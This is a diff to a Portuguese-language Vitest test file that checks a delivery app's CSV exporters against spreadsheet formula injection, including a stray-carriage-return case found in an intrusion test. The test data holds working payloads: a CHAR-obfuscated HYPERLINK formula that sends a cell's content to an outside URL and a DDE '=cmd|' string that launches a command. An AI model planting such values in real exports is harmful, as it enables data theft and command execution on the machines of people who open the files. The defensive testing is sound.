@@ -1,4 +1,5 @@
 import { describe, it, expect } from "vitest";
+import * as XLSX from "xlsx";
 import {
   decodificarArquivo,
   detectarSeparador,
@@ -227,8 +228,7 @@ describe("montarCSVProdutos, proteção contra CSV injection (I1)", () => {
 
   it("caractere perigoso no meio do nome (não no início) não é prefixado", () => {
     const csv = montarCSVProdutos([{ name: "Combo=Duplo", price: 10, category: "Pratos" }]);
-    const linhaProduto = csv.split("\r\n")[1];
-    expect(linhaProduto.startsWith("Combo=Duplo")).toBe(true);
+    expect(parsearCSV(csv)[1][0]).toBe("Combo=Duplo");
   });
 
   it("continua escapando aspas/separador/quebra de linha normalmente, mesmo com prefixo de proteção", () => {
@@ -376,5 +376,91 @@ describe("validarPlanilhaEstoque", () => {
     const r = validarPlanilhaEstoque(`${cabecalho}\nX-Salada;1000000;`);
     expect(r.erros).toEqual([]);
     expect(r.itens[0].quantidade).toBe(1_000_000);
+  });
+});
+
+// Teste de intrusão (frente XSS): "Fórmula de planilha plantada pelo cliente
+// anônimo no CSV de Exportar clientes, por um CR solto no nome ou no
+// endereço". O cliente do delivery grava o nome e o endereço direto pelo
+// banco, e um CR no meio do texto saía cru, fora de aspas: o leitor de
+// planilha abria ali uma linha nova começando com fórmula. A conferência é
+// feita lendo o arquivo com um leitor de planilha de verdade (o SheetJS que o
+// projeto já usa), e não olhando o prefixo do texto.
+describe("CSV exportado não vira fórmula na planilha de quem abre", () => {
+  const HYPERLINK = "=HYPERLINK(CHAR(104)&CHAR(116)&CHAR(116)&CHAR(112)&CHAR(58)&CHAR(47)&CHAR(47)&CHAR(120)&B3)";
+  const DDE = "=cmd|' /C calc'!A0";
+  const CARGAS = [
+    `Ana\r${HYPERLINK}`,
+    `Rua X 10\r${DDE}`,
+    "Ana\r=1+1",
+    "\r=1+1",
+    "Ana,=1+1,",
+    `Ana,${DDE},`,
+    " =1+1",
+    "\t=1+1",
+    "\n=1+1",
+    "  \r\n+1+1",
+    "Ana\n=1+1",
+    "Ana\r\n@SUM(1,1)",
+    "Ana\r\n\r\n -1+1",
+    'Ana\r=1+1 "citado"',
+    "=1+1",
+    "+1+1",
+    "-1+1",
+    "@SUM(1,1)",
+  ];
+
+  /** Células com fórmula lidas pelo SheetJS, separando por `separador`. */
+  function formulas(csv, separador) {
+    const wb = XLSX.read(csv.replace(/^\uFEFF/, ""), { type: "string", FS: separador });
+    const ws = wb.Sheets[wb.SheetNames[0]];
+    return Object.entries(ws).filter(([k, c]) => !k.startsWith("!") && c.f).map(([k, c]) => `${k}: ${c.f}`);
+  }
+
+  /**
+   * Leitor que parte a linha em toda quebra, mesmo dentro de aspas: nenhuma
+   * linha pode começar com fórmula (a célula que vira várias linhas).
+   */
+  function linhasQueComecamComFormula(csv) {
+    return csv.replace(/^\uFEFF/, "").split(/\r\n|\r|\n/)
+      .map((linha) => linha.replace(/^"/, ""))
+      .filter((linha) => /^\s*[=+\-@]/.test(linha));
+  }
+
+  const EXPORTADORES = {
+    clientes: () => montarCSVClientes(CARGAS.map((c) => ({ nome: c, telefone: "51999970001", endereco: c, observacoes: c }))),
+    produtos: () => montarCSVProdutos(CARGAS.map((c) => ({ name: c, price: 10, category: c, unidade_estoque: c }))),
+    estoque: () => montarCSVEstoque(CARGAS.map((c) => ({ produto: c, quantidade: 1, minimo: 2 }))),
+  };
+
+  it.each(Object.keys(EXPORTADORES))("%s: zero fórmula lendo com ponto e vírgula e com vírgula", (tipo) => {
+    const csv = EXPORTADORES[tipo]();
+    expect(formulas(csv, ";")).toEqual([]);
+    expect(formulas(csv, ",")).toEqual([]);
+  });
+
+  it.each(Object.keys(EXPORTADORES))("%s: nenhuma linha do arquivo começa com fórmula, nem dentro de célula com quebra", (tipo) => {
+    expect(linhasQueComecamComFormula(EXPORTADORES[tipo]())).toEqual([]);
+  });
+
+  it("as linhas exatas do banco do teste de intrusão não geram fórmula", () => {
+    const linhas = [
+      { nome: `Ana\r${HYPERLINK}`, telefone: "51999970001", endereco: `Rua X 10\r${DDE}`, observacoes: null },
+      { nome: "Bruno Vizinho", telefone: "51988880000", endereco: "Rua Y 20", observacoes: null },
+    ];
+    const csv = montarCSVClientes(linhas);
+    expect(formulas(csv, ";")).toEqual([]);
+    expect(formulas(csv, ",")).toEqual([]);
+    // Lido com ";", cada cliente continua numa linha só da planilha.
+    const ws = XLSX.read(csv.replace(/^\uFEFF/, ""), { type: "string", FS: ";" }).Sheets.Sheet1;
+    expect(XLSX.utils.decode_range(ws["!ref"]).e.r).toBe(2);
+    expect(ws.A3.v).toBe("Bruno Vizinho");
+  });
+
+  it("o texto continua o mesmo na reimportação, só com a aspa simples de proteção", () => {
+    const csv = montarCSVClientes([
+      { nome: "Ana\r=1+1", telefone: "51999970001", endereco: "Rua A, 10\nfundos", observacoes: " =1+1" },
+    ]);
+    expect(parsearCSV(csv)[1]).toEqual(["Ana\r'=1+1", "51999970001", "Rua A, 10\nfundos", "' =1+1"]);
   });
 });
